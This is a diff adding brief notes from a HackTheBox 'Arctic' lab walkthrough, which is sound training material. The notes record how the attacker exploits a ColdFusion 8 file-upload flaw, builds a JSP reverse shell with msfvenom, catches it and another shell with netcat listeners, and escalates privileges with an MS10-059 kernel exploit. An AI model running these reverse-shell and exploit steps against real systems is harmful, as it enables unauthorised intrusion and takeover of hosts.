@@ -1,0 +1,35 @@
+On Machine Arctic - HackTheBox
+
+## Gaining Access
+- nmap
+- there are 3 ports open 2 of the are rpc which are less interesting 8500 i interesting but we dont know what is hosted there
+- so goto http://ip:8500
+- right path is cfide > administrator
+- search adobe cold fusion 8 exploit
+- onsearching you will get metasploit exploit as well that will also work but here we will go manual way
+- **(try that metasploit version)**
+- search for same name which was of metasploit like coldfusion 8.0.1 arbitrary file upload exploit
+- see the repo.forge something one
+- copy the python exploit code and paste it in one of the file uploader.py
+- new tab
+- msfvenom -p java/jsp_shell_reverse_tcp LHOST=ip LPORT=443 -f raw > shell.jsp
+- new tab
+- nc -nvlp 443
+- python uploader.py ip 8500 shell.jsp
+- shell recieved
+- whoami
+- net user tolis
+- systeminfo
+- netstat -ano
+- locate windows-exploit-suggester.py
+- run that tool
+- ipconfig
+- arp -a
+- whoami /priv
+- we can see ms10-059 which was chimichuri kernel exploit
+- download exploit from github
+- transfer it to machine
+- nc -nvlp 5555
+- exp.exe kaliip 5555
+- shell recieved
+- whoami
